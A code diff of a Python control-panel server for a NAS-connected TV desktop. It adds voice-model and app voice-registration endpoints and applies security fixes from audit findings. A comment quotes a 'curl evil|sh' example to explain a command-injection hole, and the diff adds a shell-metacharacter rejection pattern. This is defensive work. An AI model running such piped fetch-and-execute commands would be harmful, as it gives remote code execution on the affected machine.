+                self._json({"ok": False, "error": str(exc)}, 409)
+                return
+            self._json({"ok": True, "job": _voice_job_pub()})
+
+        elif path == "/api/voice-models/verify":
+            try:
+                _voice_start("verify")
+            except ValueError as exc:
+                self._json({"ok": False, "error": str(exc)}, 409)
+                return
+            self._json({"ok": True, "job": _voice_job_pub()})
+
+        elif path == "/api/voice-models/cancel":
+            _VOICE_JOB_STOP.set()
+            self._json({"ok": True, "job": _voice_job_pub()})
+
+        elif path == "/api/voice-models/delete":
+            if _voice_job_pub()["running"]:
+                self._json({"ok": False, "error": "先取消当前任务再删除"}, 409)
+                return
+            freed = voice_model_delete()
+            self._json({"ok": True, "freed_mb": freed})
+
+        elif path == "/api/voice-models/use":
+            engine = str(data.get("engine") or "").strip()
+            if engine not in ("vosk", "sensevoice"):
+                self._json({"ok": False, "error": "只能切到 vosk 或 sensevoice"}, 400)
+                return
+            try:
+                voice_model_use(engine)
+            except (OSError, ValueError) as exc:
+                self._json({"ok": False, "error": str(exc)}, 400)
+                return
+            out = voice_public_config(read_voice_config())
             out["ok"] = True
             self._json(out)
             return
@@ -8160,6 +9994,99 @@ class Handler(BaseHTTPRequestHandler):
             self._json({"ok": True, "count": len(clean),
                         "note": "已保存，电视桌面会自动刷新（约 3 秒内）"})
 
+        elif path == "/api/display":
+            # 面板手动选档：保存到 display.json 并立刻切，启动器下次启动照这份走。
+            try:
+                st = display_apply(data.get("mode"))
+            except ValueError as exc:
+                self._json({"ok": False, "error": str(exc)}, 400)
+                return
+            self._json(st)
+            return
+
+        elif path == "/api/tv-voice":
+            # 应用安装/升级时登记自己的语音能力（fnos-tv-voice-register 调这里）。
+            # 只认「清单里已有的磁贴」：没加进桌面的应用登记了也不会被用到，
+            # 直接报清楚，省得应用作者以为登记成功了。
+            if voice_registry is None:
+                self._json({"ok": False, "error": "语音声明模块未加载：%s"
+                            % (VOICE_REG_IMPORT_ERROR or "未知原因")}, 503)
+                return
+            action = str(data.get("action") or "").strip().lower()
+            with _TV_APPS_LOCK:
+                try:
+                    with open(TV_APPS_CONF, encoding="utf-8") as fh:
+                        conf_now = json.load(fh)
+                except (OSError, ValueError):
+                    conf_now = {"apps": [], "home": []}
+            apps_now = conf_now.get("apps") or []
+            if action == "list":
+                items = []
+                for app in apps_now:
+                    if not isinstance(app, dict):
+                        continue
+                    decl = app.get("voice")
+                    items.append({"name": app.get("name"),
+                                  "voice": decl if isinstance(decl, dict) else None,
+                                  "summary": voice_registry.describe(app)})
+                self._json({"ok": True, "apps": items})
+                return
+            if action not in ("register", "unregister"):
+                self._json({"ok": False,
+                            "error": "action 只能是 register / unregister / list"}, 400)
+                return
+            name = str(data.get("name") or "").strip()
+            cmd_sub = str(data.get("cmd") or "").strip()
+            if not (name or cmd_sub):
+                self._json({"ok": False, "error": "name 或 cmd 至少给一个"}, 400)
+                return
+            hit = None
+            if name:
+                for app in apps_now:
+                    if isinstance(app, dict) and str(app.get("name") or "").strip() == name:
+                        hit = app
+                        break
+            if hit is None and cmd_sub:
+                # 磁贴名可能被用户改过（「红果TV」→「红果短剧 TV」），按启动命令
+                # 再找一遍：应用作者只需要知道自己装的是什么命令。
+                for app in apps_now:
+                    if not isinstance(app, dict):
+                        continue
+                    hay = "%s %s" % (app.get("cmd") or "", app.get("url") or "")
+                    if cmd_sub in hay:
+                        hit = app
+                        break
+            if hit is None:
+                self._json({"ok": False,
+                            "error": "清单里没有「%s」这块磁贴，先在面板里添加这个应用"
+                                     % (name or cmd_sub)}, 404)
+                return
+            name = str(hit.get("name") or "")
+            decl = None
+            if action == "register":
+                decl = voice_registry.normalize_voice(data.get("voice"), name)
+                if not decl:
+                    self._json({"ok": False, "error":
+                                "声明里没有可用的内容：至少要 keywords/kinds，"
+                                "以及 search 的 args/socket/http 之一"}, 400)
+                    return
+                hit["voice"] = decl
+            else:
+                hit.pop("voice", None)
+            try:
+                with _TV_APPS_LOCK:
+                    ok = _tv_apps_write(conf_now.get("home") or [], apps_now)
+                if not ok:
+                    raise OSError("写入失败")
+            except OSError as exc:
+                self._json({"ok": False, "error": "写入失败：%s" % exc}, 500)
+                return
+            log("语音能力%s：%s%s" % ("登记" if decl else "撤销", name,
+                                      ("（%s）" % voice_registry.describe(hit)) if decl else ""))
+            self._json({"ok": True, "name": name, "voice": decl,
+                        "summary": voice_registry.describe(hit) if decl else "",
+                        "note": "电视桌面 3 秒内按新声明生效"})
+
         elif path == "/api/install":
             ok, err = start_install_async()
             self._json({"ok": ok, "error": err}, 200 if ok else 409)
@@ -8184,6 +10111,52 @@ class Handler(BaseHTTPRequestHandler):
 
 # ---------------------------------------------------------------- CLI 入口
 
+# 原生入口允许的可执行文件位置：只放应用中心装的包和随包发的 /usr/local/bin。
+# 桌面用户对这些目录没有写权限，管理员也不会把 shell 塞进去。
+_NATIVE_CMD_ROOTS = ("/usr/local/bin/", "/usr/local/apps/", "/var/apps/")
+_NATIVE_CMD_VOL_RE = re.compile(r"^/vol[0-9]+/@appcenter/")
+# 参数里出现这些字符就不当参数看：它们只在 shell 里有意义，说明写的人
+# 以为是 shell 命令。直接拒绝，比猜他想干什么安全。
+_NATIVE_ARG_BAD_RE = re.compile(r"[;|&$`<>(){}\[\]*?~!\"'\\\r\n\t]")
+
+
+def _native_path_allowed(path):
+    return path.startswith(_NATIVE_CMD_ROOTS) or bool(_NATIVE_CMD_VOL_RE.match(path))
+
+
+def native_cmd_ok(cmd):
+    """原生入口的 cmd 必须是「白名单目录下的一个绝对路径（+普通参数）」。
+
+    审计 2026-12-09（F-02）：原来面板接受任意字符串，启动器用 /bin/sh -c
+    执行。面板默认密码为空（局域网免密是产品语义），于是同网段任何人都能
+    加一条 `curl evil|sh` 然后让电视打开它 —— 桌面用户身份的命令执行。
+    这里不做「关键字黑名单」这种补丁式修法，直接限定形态：可执行文件必须
+    落在应用包目录或 /usr/local/bin（桌面用户对这些目录没有写权限），
+    其余 token 只当普通参数，不经过 shell。
+    升级期间可执行文件暂时不存在也放行（不能因为文件不在就把记录删掉）。
+    """
+    if not isinstance(cmd, str):
+        return False
+    cmd = cmd.strip()
+    if not cmd or len(cmd) > 512:
+        return False
+    try:
+        argv = shlex.split(cmd, posix=True)
+    except ValueError:
+        return False
+    if not argv or len(argv) > 32:
+        return False
+    exe = argv[0]
+    if not exe.startswith("/") or ".." in exe.split("/"):
+        return False
+    if any(_NATIVE_ARG_BAD_RE.search(a) for a in argv):
+        return False
+    if not _native_path_allowed(exe):
+        return False
+    # 链接也不能把它带出白名单（/usr/local/bin/xxx -> /tmp/evil）
+    return _native_path_allowed(os.path.realpath(exe))
+
+
 def normalize_tv_app_entries(items, prev_apps=None):
     """把面板提交的清单归一化，并保住每条记录的来源标记。
 
@@ -8195,11 +10168,14 @@ def normalize_tv_app_entries(items, prev_apps=None):
     - 同一个入口（原生按名字、网页按地址）只留第一条，重复提交不会攒出多块磁贴。
     """
     prev_origin = {}
+    prev_voice = {}
     for a in (prev_apps or []):
         if isinstance(a, dict):
             k = tv_app_key(a)
             if k:
                 prev_origin[k] = a.get("added_by")
+                if isinstance(a.get("voice"), dict):
+                    prev_voice[k] = a["voice"]
     clean = []
     seen = set()
     for item in items:
@@ -8210,8 +10186,15 @@ def normalize_tv_app_entries(items, prev_apps=None):
             continue
         if str(item.get("type") or "").lower() == "native" \
                 and isinstance(item.get("cmd"), str) and item["cmd"].strip():
-            entry = {"name": name, "type": "native",
-                     "cmd": item["cmd"].strip()}
+            cmd = item["cmd"].strip()
+            # 审计 2026-12-09（F-02）：面板是「任意 shell 命令输入框」时，
+            # 空密码面板 = 同网段任意人拿到桌面用户命令执行。原生入口本来
+            # 只需要「指向已装应用的一个可执行文件」，多一个字都不该给。
+            if not native_cmd_ok(cmd):
+                log("拒绝原生入口 %r：命令只允许指向已安装应用的可执行文件（%s）"
+                    % (name, cmd))
+                continue
+            entry = {"name": name, "type": "native", "cmd": cmd}
             if isinstance(item.get("icon"), str) and item["icon"].strip():
                 entry["icon"] = item["icon"].strip()
             entry["added_by"] = tv_entry_origin(
@@ -8220,6 +10203,7 @@ def normalize_tv_app_entries(items, prev_apps=None):
             if key in seen:
                 continue
             seen.add(key)
+            entry = _carry_voice(entry, item, prev_voice.get(key))
             clean.append(resolve_icon_field(entry))
             continue
         if isinstance(item.get("url"), str) and item["url"].strip():
@@ -8238,8 +10222,26 @@ def normalize_tv_app_entries(items, prev_apps=None):
             if key in seen:
                 continue
             seen.add(key)
+            entry = _carry_voice(entry, item, prev_voice.get(key))
             clean.append(entry)
     return clean
+
+
+def _carry_voice(entry, item, prev_decl):
+    """保住条目里的语音声明。
+
+    面板前端提交的是整份清单，它不认识 voice 字段——不在这里找回来，用户
+    在面板里点一次保存，所有应用登记的语音能力就被抹掉了。提交里带 voice
+    就用提交的（面板以后做编辑时走这条），否则按 key 从盘上旧记录搬回来。
+    """
+    if voice_registry is None:
+        return entry
+    decl = voice_registry.normalize_voice(item.get("voice"), entry.get("name") or "")
+    if decl is None and isinstance(prev_decl, dict):
+        decl = voice_registry.normalize_voice(prev_decl, entry.get("name") or "")
+    if decl:
+        entry["voice"] = decl
+    return entry
 
 
 def _tv_apps_write(home, apps):
@@ -8424,15 +10426,32 @@ class _UnixHTTPServer(ThreadingMixIn, UnixStreamServer):
     unix socket 上的 HTTP 服务。
 
     BaseHTTPRequestHandler 默认按 TCP 处理，client_address 是空字符串时
-    address_string() 会索引失败；这里补一个假地址，日志照常可打。
+    address_string() 会索引失败；这里补一个地址字符串，日志照常可打。
+
+    审计 v2 F-19A：原来所有 unix 连接都返回同一个键 ("unix", 0)，
+    限速器把它当成「同一个来源」——任何本机进程连续错 5 次密码，
+    **别人的**正确登录也会被一起锁掉（本机 DoS，而且日志里分不清是谁）。
+    现在用 SO_PEERCRED 拿对端 uid/pid 当键，每个进程独立计数。
     """
 
     daemon_threads = True
     allow_reuse_address = True
 
+    # Linux: SO_PEERCRED = 17，struct ucred {pid, uid, gid}
+    _SO_PEERCRED = 17
+
     def get_request(self):
         sock, _ = super().get_request()
-        return sock, ("unix", 0)
+        peer = "unix"
+        try:
+            import struct
+            raw = sock.getsockopt(socket.SOL_SOCKET, self._SO_PEERCRED,
+                                  struct.calcsize("3i"))
+            pid, uid, gid = struct.unpack("3i", raw)
+            peer = "unix:%d:%d" % (uid, pid)
+        except (OSError, ValueError, ImportError):
+            pass
+        return sock, (peer, 0)
 
 
 def cmd_serve(args):
@@ -8481,7 +10500,11 @@ def cmd_serve(args):
                         os.unlink(sock_path)
                     us = _UnixHTTPServer(sock_path, Handler)
                     us.daemon_threads = True
-                    os.chmod(sock_path, 0o666)
+                    # 0600：只有 root（统一网关 trim_http_cgi）能连。以前是 0666，
+                    # 本机任何一个普通账号都能直连这个 root 面板，绕过所有鉴权；
+                    # 现在内核把这条通道收窄到网关一条，_peer_local 才有资格信
+                    # 「unix socket 上来 = 已经过网关注册与管理员登录」。
+                    os.chmod(sock_path, 0o600)
                     log("应用网关 socket 已启动 %s" % sock_path)
                     us.serve_forever()
                 except Exception as e:
@@ -8510,6 +10533,12 @@ def cmd_apply(args):
     for k, v in vars(args).items():
         if k in DEFAULTS and v is not None:
             values[k] = v
+    if getattr(args, "panel_pwd_stdin", False):
+        # stdin 优先：调用方（安装/设置回调）用它替代 --panel-pwd
+        try:
+            values["panel_pwd"] = sys.stdin.readline().rstrip("\r\n")
+        except Exception:
+            pass
     if getattr(args, "keep_pwd", False):
         values["panel_pwd"] = current["panel_pwd"]
     # 面板密码语义由用户明确拍板：**留空 = 局域网免密访问**。
@@ -8599,6 +10628,10 @@ def build_parser():
     p = sub.add_parser("apply")
     add_conf_opts(p)
     p.add_argument("--keep-pwd", dest="keep_pwd", action="store_true")
+    # 审计 v2 F-16：口令不要出现在 argv（/proc/<pid>/cmdline 全机可读，
+    # 任何本地账号 `ps` 一下就能看到）。改成从 stdin 读一行。
+    p.add_argument("--panel-pwd-stdin", dest="panel_pwd_stdin",
+                   action="store_true")
     p.set_defaults(func=cmd_apply)
 
     p = sub.add_parser("desktop")
@@ -8707,6 +10740,12 @@ def _gateway_selfheal(delay=15):
                         os.unlink(path)
                     except OSError:
                         pass
+        # 改完库还得让网关真的重新读一遍：这一步以前没做，库是对的、网关里
+        # 却还是空的，手机点开照样 Not Found。
+        try:
+            ensure_gateway_upstream(settle=12, tries=1)
+        except Exception as exc:               # noqa: BLE001
+            log("启动期网关核对失败：%r" % (exc,))
 
     threading.Thread(target=run, name="gateway-selfheal", daemon=True).start()
 
